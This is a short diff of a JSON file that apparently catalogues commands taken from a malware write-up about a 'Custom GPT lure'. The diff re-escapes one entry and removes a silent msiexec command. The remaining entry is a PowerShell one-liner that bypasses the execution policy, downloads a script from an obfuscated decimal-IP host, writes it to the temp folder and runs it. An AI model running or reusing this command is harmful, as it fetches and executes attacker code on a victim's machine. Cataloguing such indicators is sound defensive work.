@@ -13,15 +13,8 @@
   {
    "kind": "script",
    "platform": "windows",
-   "raw": "\\\"C:\\\\WINDOWS\\\\system32\\\\WindowsPowerShell\\\\v1.0\\\\PowerShell.exe\\\" -ExecutionPolicy Bypass \\\"irm 1614733393/12 | Out-File $env:temp\\\\1777.ps1;& $env:temp\\\\1777.ps1\\\"",
+   "raw": "\"C:\\WINDOWS\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe\" -ExecutionPolicy Bypass \"irm 1614733393/12 | Out-File $env:temp\\1777.ps1;& $env:temp\\1777.ps1\"",
    "section": "The Custom GPT lure"
-  },
-  {
-   "kind": "command",
-   "platform": "windows",
-   "raw": "msiexec /qn /norestart",
-   "program": "msiexec.exe",
-   "section": "Stage 1: Numbers all the way down"
   }
  ]
 }
